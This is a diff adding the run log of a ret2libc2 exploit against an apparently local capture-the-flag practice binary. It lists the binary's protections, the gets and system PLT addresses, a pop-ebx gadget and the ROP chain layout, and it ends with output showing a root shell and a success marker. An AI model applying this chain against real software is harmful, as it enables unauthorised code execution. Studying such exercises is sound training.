@@ -1,0 +1,27 @@
+[*] '/pwn/binaries/ret2libc2'
+    Arch:       i386-32-little
+    RELRO:      Partial RELRO
+    Stack:      No canary found
+    NX:         NX enabled
+    PIE:        No PIE (0x8048000)
+    Stripped:   No
+    Debuginfo:  Yes
+[*] gets@plt   = 0x8048460
+[*] system@plt = 0x8048490
+[*] buf2       = 0x804a080
+[+] 0x804843d 处是 pop ebx; ret
+[*] 方案 B: [gets][pop_ebx][buf2][system][fake_ret][buf2]
+[x] Starting local process '/pwn/binaries/ret2libc2'
+[+] Starting local process '/pwn/binaries/ret2libc2': pid 11
+[x] Receiving all data
+[x] Receiving all data: 0B
+[x] Receiving all data: 6B
+[x] Receiving all data: 45B
+[x] Receiving all data: 52B
+[x] Receiving all data: 119B
+[*] Process '/pwn/binaries/ret2libc2' stopped with exit code -11 (SIGSEGV) (pid 11)
+[+] Receiving all data: Done (119B)
+PWNED
+uid=0(root) gid=0(root) groups=0(root)
+x86_64
+[+] 验证标记 PWNED 已出现，exploit 成功
